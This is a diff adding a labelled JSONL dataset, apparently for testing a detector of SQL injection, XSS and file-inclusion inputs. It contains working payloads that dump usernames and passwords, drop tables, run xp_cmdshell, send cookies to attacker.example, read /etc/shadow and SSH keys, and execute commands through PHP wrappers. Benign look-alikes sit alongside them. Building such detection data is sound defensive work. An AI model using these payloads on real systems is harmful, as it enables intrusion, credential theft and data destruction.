@@ -1,0 +1,109 @@
+{"id": 1, "attack_type": "sqli", "label": "malicious", "difficulty": "easy", "technique": "tautology", "payload": "' OR '1'='1"}
+{"id": 2, "attack_type": "sqli", "label": "malicious", "difficulty": "easy", "technique": "tautology + comment", "payload": "1' OR 1=1--"}
+{"id": 3, "attack_type": "sqli", "label": "malicious", "difficulty": "easy", "technique": "auth bypass comment", "payload": "admin'-- "}
+{"id": 4, "attack_type": "sqli", "label": "malicious", "difficulty": "easy", "technique": "mysql hash comment", "payload": "' oR 1=1#"}
+{"id": 5, "attack_type": "sqli", "label": "malicious", "difficulty": "medium", "technique": "column enumeration", "payload": "1' ORDER BY 10-- -"}
+{"id": 6, "attack_type": "sqli", "label": "malicious", "difficulty": "medium", "technique": "union extraction", "payload": "1' UNION SELECT NULL,username,password FROM users-- -"}
+{"id": 7, "attack_type": "sqli", "label": "malicious", "difficulty": "medium", "technique": "schema enumeration", "payload": "1' OR 1=1 UNION SELECT NULL,table_name FROM information_schema.tables-- -"}
+{"id": 8, "attack_type": "sqli", "label": "malicious", "difficulty": "hard", "technique": "inline-comment keyword evasion", "payload": "1' /*!50000UnIoN*/ /*!50000SeLeCt*/ 1,@@version,3-- -"}
+{"id": 9, "attack_type": "sqli", "label": "malicious", "difficulty": "hard", "technique": "comment-as-whitespace", "payload": "1'/**/UNION/**/SELECT/**/NULL,LOAD_FILE(0x2f6574632f706173737764)-- -"}
+{"id": 10, "attack_type": "sqli", "label": "malicious", "difficulty": "medium", "technique": "time-based mysql", "payload": "1' AND SLEEP(5)-- -"}
+{"id": 11, "attack_type": "sqli", "label": "malicious", "difficulty": "medium", "technique": "time-based mssql", "payload": "1';WAITFOR DELAY '0:0:5'--"}
+{"id": 12, "attack_type": "sqli", "label": "malicious", "difficulty": "medium", "technique": "time-based postgres", "payload": "1'||(SELECT pg_sleep(5))||'"}
+{"id": 13, "attack_type": "sqli", "label": "malicious", "difficulty": "hard", "technique": "error-based extractvalue", "payload": "1' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT database())))-- -"}
+{"id": 14, "attack_type": "sqli", "label": "malicious", "difficulty": "hard", "technique": "error-based convert", "payload": "1' AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))--"}
+{"id": 15, "attack_type": "sqli", "label": "malicious", "difficulty": "hard", "technique": "boolean blind substring", "payload": "1' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>64-- -"}
+{"id": 16, "attack_type": "sqli", "label": "malicious", "difficulty": "medium", "technique": "stacked destructive", "payload": "1'; DROP TABLE users;--"}
+{"id": 17, "attack_type": "sqli", "label": "malicious", "difficulty": "hard", "technique": "stacked command exec", "payload": "1'; EXEC xp_cmdshell('whoami');--"}
+{"id": 18, "attack_type": "sqli", "label": "malicious", "difficulty": "hard", "technique": "file write", "payload": "' OR 1=1 LIMIT 1 INTO OUTFILE '/var/www/html/out.txt'-- -"}
+{"id": 19, "attack_type": "sqli", "label": "malicious", "difficulty": "hard", "technique": "url-encoded tautology", "payload": "%27%20OR%20%271%27%3D%271"}
+{"id": 20, "attack_type": "sqli", "label": "malicious", "difficulty": "hard", "technique": "double url-encoded union", "payload": "1%2527%2520UNION%2520SELECT%2520NULL%252CNULL--%2520-"}
+{"id": 21, "attack_type": "sqli", "label": "benign", "difficulty": "easy", "technique": "plain text", "payload": "John Smith"}
+{"id": 22, "attack_type": "sqli", "label": "benign", "difficulty": "hard", "technique": "name with apostrophe", "payload": "O'Brien"}
+{"id": 23, "attack_type": "sqli", "label": "benign", "difficulty": "hard", "technique": "english containing sql words", "payload": "Please select a size and drop me a line if you need help"}
+{"id": 24, "attack_type": "sqli", "label": "benign", "difficulty": "hard", "technique": "english containing union", "payload": "Union Station ticket office opens at 9 or 10 depending on the day"}
+{"id": 25, "attack_type": "sqli", "label": "benign", "difficulty": "hard", "technique": "text with double dash", "payload": "Wait -- that's not what I meant"}
+{"id": 26, "attack_type": "sqli", "label": "benign", "difficulty": "medium", "technique": "numeric id", "payload": "10482"}
+{"id": 27, "attack_type": "sqli", "label": "benign", "difficulty": "medium", "technique": "plain select statement", "payload": "SELECT id, name FROM customers WHERE id = 5"}
+{"id": 28, "attack_type": "sqli", "label": "benign", "difficulty": "hard", "technique": "cte + window function", "payload": "WITH monthly_sales AS (SELECT customer_id, SUM(amount) AS total FROM orders WHERE order_date >= 20240101 GROUP BY customer_id) SELECT customer_id, total, RANK() OVER (ORDER BY total DESC) AS sales_rank FROM monthly_sales WHERE total > 1000"}
+{"id": 29, "attack_type": "sqli", "label": "benign", "difficulty": "hard", "technique": "multi-join aggregation", "payload": "SELECT c.name, COUNT(o.id) AS order_count, AVG(o.amount) AS avg_amount FROM customers c INNER JOIN orders o ON c.id = o.customer_id LEFT JOIN returns r ON o.id = r.order_id WHERE r.id IS NULL GROUP BY c.name HAVING COUNT(o.id) > 5 ORDER BY avg_amount DESC LIMIT 20"}
+{"id": 30, "attack_type": "sqli", "label": "benign", "difficulty": "hard", "technique": "correlated subquery", "payload": "SELECT e.id, e.name FROM employees e WHERE e.salary > (SELECT AVG(salary) FROM employees WHERE department_id = e.department_id) AND EXISTS (SELECT 1 FROM projects p WHERE p.lead_id = e.id)"}
+{"id": 31, "attack_type": "sqli", "label": "benign", "difficulty": "hard", "technique": "legit union of two tables", "payload": "SELECT id, name, email FROM active_users WHERE created_at > 20230101 UNION ALL SELECT id, name, email FROM archived_users WHERE archived_at > 20230101 ORDER BY name"}
+{"id": 32, "attack_type": "sqli", "label": "benign", "difficulty": "hard", "technique": "balanced string literals", "payload": "SELECT name, city FROM customers WHERE city = 'Mumbai' AND status = 'active' AND name LIKE 'A%' ORDER BY name"}
+{"id": 33, "attack_type": "sqli", "label": "benign", "difficulty": "hard", "technique": "case expression", "payload": "SELECT product_id, SUM(quantity) AS units, CASE WHEN SUM(quantity) > 1000 THEN 1 WHEN SUM(quantity) > 100 THEN 2 ELSE 3 END AS tier FROM order_items GROUP BY product_id"}
+{"id": 34, "attack_type": "sqli", "label": "benign", "difficulty": "medium", "technique": "email address", "payload": "priya.sharma+orders@example.com"}
+{"id": 35, "attack_type": "sqli", "label": "benign", "difficulty": "hard", "technique": "search query with operators", "payload": "cheap flights AND hotels OR packages Mumbai to Goa"}
+{"id": 36, "attack_type": "sqli", "label": "benign", "difficulty": "medium", "technique": "sentence with equals", "payload": "Set x = 1 or y = 2 in the config file"}
+{"id": 37, "attack_type": "xss", "label": "malicious", "difficulty": "easy", "technique": "script tag", "payload": "<script>alert(1)</script>"}
+{"id": 38, "attack_type": "xss", "label": "malicious", "difficulty": "easy", "technique": "img onerror", "payload": "<img src=x onerror=alert(1)>"}
+{"id": 39, "attack_type": "xss", "label": "malicious", "difficulty": "easy", "technique": "svg onload", "payload": "<svg/onload=alert(1)>"}
+{"id": 40, "attack_type": "xss", "label": "malicious", "difficulty": "medium", "technique": "attribute breakout", "payload": "\"><script>alert(document.cookie)</script>"}
+{"id": 41, "attack_type": "xss", "label": "malicious", "difficulty": "medium", "technique": "attribute breakout event handler", "payload": "\" autofocus onfocus=alert(1) x=\""}
+{"id": 42, "attack_type": "xss", "label": "malicious", "difficulty": "medium", "technique": "javascript uri", "payload": "<a href=\"javascript:alert(1)\">click</a>"}
+{"id": 43, "attack_type": "xss", "label": "malicious", "difficulty": "medium", "technique": "iframe javascript uri", "payload": "<iframe src=\"javascript:alert(1)\"></iframe>"}
+{"id": 44, "attack_type": "xss", "label": "malicious", "difficulty": "medium", "technique": "body onload", "payload": "<body onload=alert(1)>"}
+{"id": 45, "attack_type": "xss", "label": "malicious", "difficulty": "medium", "technique": "html5 details ontoggle", "payload": "<details open ontoggle=alert(1)>"}
+{"id": 46, "attack_type": "xss", "label": "malicious", "difficulty": "medium", "technique": "input autofocus", "payload": "<input autofocus onfocus=alert(1)>"}
+{"id": 47, "attack_type": "xss", "label": "malicious", "difficulty": "hard", "technique": "mixed-case tag", "payload": "<ScRiPt>alert(1)</sCrIpT>"}
+{"id": 48, "attack_type": "xss", "label": "malicious", "difficulty": "hard", "technique": "base64 eval", "payload": "<img src=x onerror=eval(atob('YWxlcnQoMSk='))>"}
+{"id": 49, "attack_type": "xss", "label": "malicious", "difficulty": "hard", "technique": "html entity encoded handler", "payload": "<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>"}
+{"id": 50, "attack_type": "xss", "label": "malicious", "difficulty": "hard", "technique": "url-encoded script", "payload": "%3Cscript%3Ealert(1)%3C%2Fscript%3E"}
+{"id": 51, "attack_type": "xss", "label": "malicious", "difficulty": "hard", "technique": "cookie exfiltration", "payload": "<script>new Image().src='https://attacker.example/c?='+document.cookie</script>"}
+{"id": 52, "attack_type": "xss", "label": "malicious", "difficulty": "hard", "technique": "js string breakout", "payload": "';alert(String.fromCharCode(88,83,83))//"}
+{"id": 53, "attack_type": "xss", "label": "malicious", "difficulty": "hard", "technique": "svg animate", "payload": "<svg><animate onbegin=alert(1) attributeName=x dur=1s>"}
+{"id": 54, "attack_type": "xss", "label": "malicious", "difficulty": "hard", "technique": "data uri object", "payload": "<object data=\"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\">"}
+{"id": 55, "attack_type": "xss", "label": "malicious", "difficulty": "hard", "technique": "mutation xss", "payload": "<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>"}
+{"id": 56, "attack_type": "xss", "label": "malicious", "difficulty": "hard", "technique": "polyglot", "payload": "javascript:/*--></title></style></textarea></script><svg/onload='+/\"/+/onmouseover=1/+/[*/[]/+alert(1)//'>"}
+{"id": 57, "attack_type": "xss", "label": "benign", "difficulty": "easy", "technique": "plain text", "payload": "Hello, I would like to order two items"}
+{"id": 58, "attack_type": "xss", "label": "benign", "difficulty": "medium", "technique": "bold markup", "payload": "<b>Hello</b> world"}
+{"id": 59, "attack_type": "xss", "label": "benign", "difficulty": "medium", "technique": "paragraph markup", "payload": "<p>Welcome to our store. Free shipping over $50.</p>"}
+{"id": 60, "attack_type": "xss", "label": "benign", "difficulty": "medium", "technique": "safe link", "payload": "<a href=\"https://example.com/docs\">Documentation</a>"}
+{"id": 61, "attack_type": "xss", "label": "benign", "difficulty": "medium", "technique": "safe image", "payload": "<img src=\"/images/logo.png\" alt=\"Company logo\">"}
+{"id": 62, "attack_type": "xss", "label": "benign", "difficulty": "medium", "technique": "div with classes", "payload": "<div class=\"card\"><h2>Title</h2><p>Body text</p></div>"}
+{"id": 63, "attack_type": "xss", "label": "benign", "difficulty": "hard", "technique": "less-than in math", "payload": "5 < 10 and 20 > 15, so x < y && y > z"}
+{"id": 64, "attack_type": "xss", "label": "benign", "difficulty": "hard", "technique": "code in prose", "payload": "if (a < b && c > d) { return a; } else { return b; }"}
+{"id": 65, "attack_type": "xss", "label": "benign", "difficulty": "hard", "technique": "prose mentioning script tag", "payload": "Use the script element to embed JavaScript; see the MDN guide for details."}
+{"id": 66, "attack_type": "xss", "label": "benign", "difficulty": "hard", "technique": "prose mentioning onclick", "payload": "Inline onclick handlers are discouraged, prefer addEventListener instead"}
+{"id": 67, "attack_type": "xss", "label": "benign", "difficulty": "hard", "technique": "prose mentioning alert", "payload": "Please alert users when the build fails and javascript tests do not pass"}
+{"id": 68, "attack_type": "xss", "label": "benign", "difficulty": "hard", "technique": "heart emoticon", "payload": "I <3 coding and coffee"}
+{"id": 69, "attack_type": "xss", "label": "benign", "difficulty": "medium", "technique": "email address", "payload": "support@example.com"}
+{"id": 70, "attack_type": "xss", "label": "benign", "difficulty": "hard", "technique": "json string", "payload": "{\"name\":\"Asha\",\"bio\":\"Loves <hiking> & photography\",\"age\":29}"}
+{"id": 71, "attack_type": "xss", "label": "benign", "difficulty": "hard", "technique": "url with query", "payload": "https://example.com/search?q=red+shoes&sort=price&page=2"}
+{"id": 72, "attack_type": "xss", "label": "benign", "difficulty": "hard", "technique": "markdown", "payload": "**Bold** and _italic_ with a [link](https://example.com) and `inline code`"}
+{"id": 73, "attack_type": "lfi", "label": "malicious", "difficulty": "easy", "technique": "basic traversal", "payload": "../../../../etc/passwd"}
+{"id": 74, "attack_type": "lfi", "label": "malicious", "difficulty": "easy", "technique": "absolute path", "payload": "/etc/passwd"}
+{"id": 75, "attack_type": "lfi", "label": "malicious", "difficulty": "easy", "technique": "windows traversal", "payload": "..\\..\\..\\windows\\win.ini"}
+{"id": 76, "attack_type": "lfi", "label": "malicious", "difficulty": "easy", "technique": "windows absolute", "payload": "C:\\windows\\win.ini"}
+{"id": 77, "attack_type": "lfi", "label": "malicious", "difficulty": "medium", "technique": "shadow file", "payload": "../../../../etc/shadow"}
+{"id": 78, "attack_type": "lfi", "label": "malicious", "difficulty": "medium", "technique": "ssh key", "payload": "../../../../root/.ssh/id_rsa"}
+{"id": 79, "attack_type": "lfi", "label": "malicious", "difficulty": "medium", "technique": "proc environ", "payload": "/proc/self/environ"}
+{"id": 80, "attack_type": "lfi", "label": "malicious", "difficulty": "medium", "technique": "log poisoning target", "payload": "../../../../var/log/apache2/access.log"}
+{"id": 81, "attack_type": "lfi", "label": "malicious", "difficulty": "medium", "technique": "auth log", "payload": "../../../../var/log/auth.log"}
+{"id": 82, "attack_type": "lfi", "label": "malicious", "difficulty": "hard", "technique": "nested traversal filter bypass", "payload": "....//....//....//etc/passwd"}
+{"id": 83, "attack_type": "lfi", "label": "malicious", "difficulty": "hard", "technique": "url-encoded traversal", "payload": "..%2f..%2f..%2fetc%2fpasswd"}
+{"id": 84, "attack_type": "lfi", "label": "malicious", "difficulty": "hard", "technique": "fully encoded dots", "payload": "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd"}
+{"id": 85, "attack_type": "lfi", "label": "malicious", "difficulty": "hard", "technique": "double url-encoded", "payload": "..%252f..%252f..%252fetc%252fpasswd"}
+{"id": 86, "attack_type": "lfi", "label": "malicious", "difficulty": "hard", "technique": "overlong utf-8", "payload": "..%c0%af..%c0%af..%c0%afetc/passwd"}
+{"id": 87, "attack_type": "lfi", "label": "malicious", "difficulty": "hard", "technique": "null byte extension bypass", "payload": "../../../../etc/passwd%00.png"}
+{"id": 88, "attack_type": "lfi", "label": "malicious", "difficulty": "hard", "technique": "php filter wrapper", "payload": "php://filter/convert.base64-encode/resource=index.php"}
+{"id": 89, "attack_type": "lfi", "label": "malicious", "difficulty": "hard", "technique": "php input wrapper", "payload": "php://input"}
+{"id": 90, "attack_type": "lfi", "label": "malicious", "difficulty": "hard", "technique": "data wrapper", "payload": "data://text/plain;base64,PD9waHAgc3lzdGVtKCdpZCcpOyA/Pg=="}
+{"id": 91, "attack_type": "lfi", "label": "malicious", "difficulty": "hard", "technique": "expect wrapper", "payload": "expect://id"}
+{"id": 92, "attack_type": "lfi", "label": "malicious", "difficulty": "hard", "technique": "file scheme", "payload": "file:///etc/passwd"}
+{"id": 93, "attack_type": "lfi", "label": "malicious", "difficulty": "hard", "technique": "windows hosts via nested traversal", "payload": "....//....//....//windows/system32/drivers/etc/hosts"}
+{"id": 94, "attack_type": "lfi", "label": "benign", "difficulty": "easy", "technique": "simple page name", "payload": "about"}
+{"id": 95, "attack_type": "lfi", "label": "benign", "difficulty": "easy", "technique": "language code", "payload": "en_US"}
+{"id": 96, "attack_type": "lfi", "label": "benign", "difficulty": "medium", "technique": "relative file", "payload": "reports/2024/q3-summary.pdf"}
+{"id": 97, "attack_type": "lfi", "label": "benign", "difficulty": "medium", "technique": "image path", "payload": "images/logo.png"}
+{"id": 98, "attack_type": "lfi", "label": "benign", "difficulty": "medium", "technique": "upload name", "payload": "uploads/invoice_1042.pdf"}
+{"id": 99, "attack_type": "lfi", "label": "benign", "difficulty": "medium", "technique": "php page", "payload": "user_profile.php"}
+{"id": 100, "attack_type": "lfi", "label": "benign", "difficulty": "medium", "technique": "locale file", "payload": "locale/en_US/messages.json"}
+{"id": 101, "attack_type": "lfi", "label": "benign", "difficulty": "medium", "technique": "min css", "payload": "css/main.min.css"}
+{"id": 102, "attack_type": "lfi", "label": "benign", "difficulty": "hard", "technique": "single parent reference", "payload": "../assets/style.css"}
+{"id": 103, "attack_type": "lfi", "label": "benign", "difficulty": "hard", "technique": "filename with dots", "payload": "v1.2.3-release-notes.txt"}
+{"id": 104, "attack_type": "lfi", "label": "benign", "difficulty": "hard", "technique": "filename containing passwd", "payload": "passwd_policy_2024.pdf"}
+{"id": 105, "attack_type": "lfi", "label": "benign", "difficulty": "hard", "technique": "filename containing etc", "payload": "etcetera-notes.txt"}
+{"id": 106, "attack_type": "lfi", "label": "benign", "difficulty": "hard", "technique": "windows user document", "payload": "C:\\Users\\Public\\Documents\\report.docx"}
+{"id": 107, "attack_type": "lfi", "label": "benign", "difficulty": "hard", "technique": "https url", "payload": "https://example.com/files/report.pdf"}
+{"id": 108, "attack_type": "lfi", "label": "benign", "difficulty": "hard", "technique": "prose mentioning passwd", "payload": "How do I reset my passwd on Linux? The file lives somewhere under the system config directory"}
+{"id": 109, "attack_type": "lfi", "label": "benign", "difficulty": "hard", "technique": "filename with spaces", "payload": "Annual Report 2024 (final).pdf"}
